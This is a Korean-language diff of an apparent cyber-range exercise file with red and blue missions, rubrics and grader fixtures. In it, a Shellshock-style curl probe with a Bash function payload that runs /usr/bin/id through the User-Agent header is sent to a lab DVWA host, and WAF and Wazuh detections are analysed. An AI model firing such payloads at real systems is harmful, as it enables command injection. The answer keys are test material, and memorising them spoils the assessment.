-      "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"
+    answer: '학습자 시도: cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+      R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+      curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"
 
       시스템 반응: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고 적용
       결과를 만들지 않는다.
 
-      학습자의 해석: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음
-      확인을 설명한다.'
-    explanation: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다.
+      학습자의 해석: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이 남는다. DVWA는
+      CGI가 아니므로 실행 조건이 없다(교재 7.7). 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
+    explanation: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이 남는다.
+      DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7).
     equivalents:
     - 의미가 같으면 띄어쓰기·명령 옵션 순서·동등한 DQL 괄호·한국어 표현 차이를 허용한다. 단 대상, 시간 범위, 증거와 결론은 일치해야 한다.
     common_errors:
@@ -425,17 +498,24 @@ red_missions:
     - 세 항목 중 하나를 비우거나 명령만 제출
     - 실행하지 않은 대응을 적용한 것처럼 결과 작성
     sections:
-      input: 'curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab'' "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"'
+      input: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"'
       output: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고 적용
         결과를 만들지 않는다.
-      interpretation: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다. 예시와 실측이 다르면 실측 근거에 따라 판정
-        범위와 다음 확인을 설명한다.
+      interpretation: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이
+        남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7). 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
   rubric:
   - id: input
     points: 6
     description: 학습자 시도의 미션 적합성과 실제 증거 연결을 평가한다.
-    full_credit: 'curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab''
-      "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"'
+    full_credit: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+      R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+      curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"'
     partial_credit: 목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다.
     zero_credit: 미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
     partial_points: 3
@@ -450,8 +530,8 @@ red_missions:
   - id: interpretation
     points: 4
     description: 학습자의 해석의 미션 적합성과 실제 증거 연결을 평가한다.
-    full_credit: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음
-      확인을 설명한다.
+    full_credit: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이 남는다.
+      DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7). 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     partial_credit: 목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다.
     zero_credit: 미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
     partial_points: 2
@@ -461,15 +541,24 @@ red_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-red-02
-      instructor_evidence: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다.
-      action_confirmed: 'curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab''
-        "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"'
+      instructor_evidence: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이
+        남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7).
+      action_confirmed: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"'
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
-      input: 'curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab'' "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"'
-      output: '제공된 회귀 사건 자료를 확인했다: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다.'
-      interpretation: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다. 예시와 실측이 다르면 실측 근거에 따라 판정
-        범위와 다음 확인을 설명한다.
+      input: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"'
+      output: '제공된 회귀 사건 자료를 확인했다: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt),
+        CRS 932170이 남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7).'
+      interpretation: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이
+        남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7). 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 15
     - 15
@@ -494,15 +583,20 @@ red_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-red-02
-      instructor_evidence: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다.
-      action_confirmed: 'curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab''
-        "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"'
+      instructor_evidence: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이
+        남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7).
+      action_confirmed: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"'
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: ''
-      output: '제공된 회귀 사건 자료를 확인했다: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다.'
-      interpretation: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다. 예시와 실측이 다르면 실측 근거에 따라 판정
-        범위와 다음 확인을 설명한다.
+      output: '제공된 회귀 사건 자료를 확인했다: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt),
+        CRS 932170이 남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7).'
+      interpretation: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이
+        남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7). 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 0
     - 9
@@ -512,15 +606,23 @@ red_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-red-02
-      instructor_evidence: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다.
-      action_confirmed: 'curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab''
-        "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"'
+      instructor_evidence: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이
+        남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7).
+      action_confirmed: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"'
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
-      input: 'curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab'' "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"'
+      input: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"'
       output: ''
-      interpretation: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다. 예시와 실측이 다르면 실측 근거에 따라 판정
-        범위와 다음 확인을 설명한다.
+      interpretation: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이
+        남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7). 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 0
     - 10
@@ -530,13 +632,22 @@ red_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-red-02
-      instructor_evidence: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다.
-      action_confirmed: 'curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab''
-        "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"'
+      instructor_evidence: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이
+        남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7).
+      action_confirmed: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"'
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
-      input: 'curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab'' "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"'
-      output: '제공된 회귀 사건 자료를 확인했다: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다.'
+      input: 'cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"'
+      output: '제공된 회귀 사건 자료를 확인했다: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt),
+        CRS 932170이 남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7).'
       interpretation: ''
     expected_score_range:
     - 0
@@ -561,25 +672,32 @@ red_missions:
       - 학습자의 해석의 미션 적합성과 실제 증거 연결을 평가한다. (4점)
       acceptable_methods:
       - 의미가 같으면 띄어쓰기·명령 옵션 순서·동등한 DQL 괄호·한국어 표현 차이를 허용한다. 단 대상, 시간 범위, 증거와 결론은 일치해야 한다.
-      - '채점자 기준 답안: 학습자 시도: curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf
-        xoc-lab'' "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG"
+      - '채점자 기준 답안: 학습자 시도: cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"
 
         시스템 반응: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고
         적용 결과를 만들지 않는다.
 
-        학습자의 해석: Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음
-        확인을 설명한다.'
+        학습자의 해석: User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS 932170이 남는다.
+        DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7). 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
       - '세부 배점과 부분 인정:
 
-        input 6점: 만점=curl -ksS -A "$XOC_TAG-shellshock" -H ''Host: dvwa.xoc.range'' -H ''X-Lab-Probe: () { :;}; printf xoc-lab''
-        "https://{{WEB_ENTRY}}/cgi-bin/xoc-probe?xoc_tag=$XOC_TAG" 부분 3점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련
-        없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
+        input 6점: 만점=cd ~ && mkdir -p xoc-lf && cd xoc-lf
+
+        R="--resolve dvwa.xoc.range:443:{{WEB_ENTRY}}"; C="-b jar -c jar"; U=https://dvwa.xoc.range
+
+        curl -ks $R -o /dev/null -w ''%{http_code}\n'' -A ''() { :; }; echo; /usr/bin/id'' "$U/login.php?xoc_tag=$XOC_TAG"
+        부분 3점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
 
         output 5점: 만점=해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만
         제시하고 적용 결과를 만들지 않는다. 부분 2점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
 
-        interpretation 4점: 만점=Bash 함수 형식과 printf 표식을 전송한다. CGI 부재나 WAF 차단도 가능한 결과이며 실제 취약 Bash 실행과 구별한다. 예시와 실측이 다르면 실측 근거에
-        따라 판정 범위와 다음 확인을 설명한다. 부분 2점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.'
+        interpretation 4점: 만점=User-Agent에 Bash 함수 형식을 넣어 login.php에 보낸다. 403과 Wazuh 31166(Shellshock attack attempt), CRS
+        932170이 남는다. DVWA는 CGI가 아니므로 실행 조건이 없다(교재 7.7). 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다. 부분 2점=목적과 핵심 의미는 맞지만 대상·시각·근거
+        또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.'
       - 출력 예시는 실측이 아니다. 실제 사건 증거와 일치하는 다른 값·오류·결과 부재를 인정하며, 미실행 조치의 결과는 요구하지 않는다. 세 항목의 중복 문구만으로 점수를 주지 않는다.
       negative_signs:
       - 표식·계정·대상이 현재 배틀과 불일치
@@ -659,9 +777,10 @@ blue_missions:
       시스템 반응: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고 적용
       결과를 만들지 않는다.
 
-      학습자의 해석: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을
-      설명한다.'
-    explanation: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      학습자의 해석: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에
+      존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
+    explanation: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에
+      존재한다고 단정하지 않는다.
     equivalents:
     - 의미가 같으면 띄어쓰기·명령 옵션 순서·동등한 DQL 괄호·한국어 표현 차이를 허용한다. 단 대상, 시간 범위, 증거와 결론은 일치해야 한다.
     common_errors:
@@ -674,8 +793,8 @@ blue_missions:
       input: full_log:"xoc-web-07"
       output: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고 적용
         결과를 만들지 않는다.
-      interpretation: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와
-        다음 확인을 설명한다.
+      interpretation: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이
+        서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
   rubric:
   - id: input
     points: 6
@@ -695,8 +814,8 @@ blue_missions:
   - id: interpretation
     points: 4
     description: 학습자의 해석의 미션 적합성과 실제 증거 연결을 평가한다.
-    full_credit: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음
-      확인을 설명한다.
+    full_credit: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에
+      존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     partial_credit: 목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다.
     zero_credit: 미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
     partial_points: 2
@@ -706,14 +825,16 @@ blue_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-blue-01
-      instructor_evidence: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: full_log:"xoc-web-07"
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: full_log:"xoc-web-07"
-      output: '제공된 회귀 사건 자료를 확인했다: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
-      interpretation: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와
-        다음 확인을 설명한다.
+      output: '제공된 회귀 사건 자료를 확인했다: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스
+        근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
+      interpretation: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이
+        서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 15
     - 15
@@ -738,14 +859,16 @@ blue_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-blue-01
-      instructor_evidence: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: full_log:"xoc-web-07"
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: ''
-      output: '제공된 회귀 사건 자료를 확인했다: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
-      interpretation: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와
-        다음 확인을 설명한다.
+      output: '제공된 회귀 사건 자료를 확인했다: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스
+        근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
+      interpretation: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이
+        서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 0
     - 9
@@ -755,14 +878,15 @@ blue_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-blue-01
-      instructor_evidence: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: full_log:"xoc-web-07"
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: full_log:"xoc-web-07"
       output: ''
-      interpretation: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와
-        다음 확인을 설명한다.
+      interpretation: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이
+        서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 0
     - 10
@@ -772,12 +896,14 @@ blue_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-blue-01
-      instructor_evidence: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: full_log:"xoc-web-07"
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: full_log:"xoc-web-07"
-      output: '제공된 회귀 사건 자료를 확인했다: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
+      output: '제공된 회귀 사건 자료를 확인했다: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스
+        근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
       interpretation: ''
     expected_score_range:
     - 0
@@ -807,8 +933,8 @@ blue_missions:
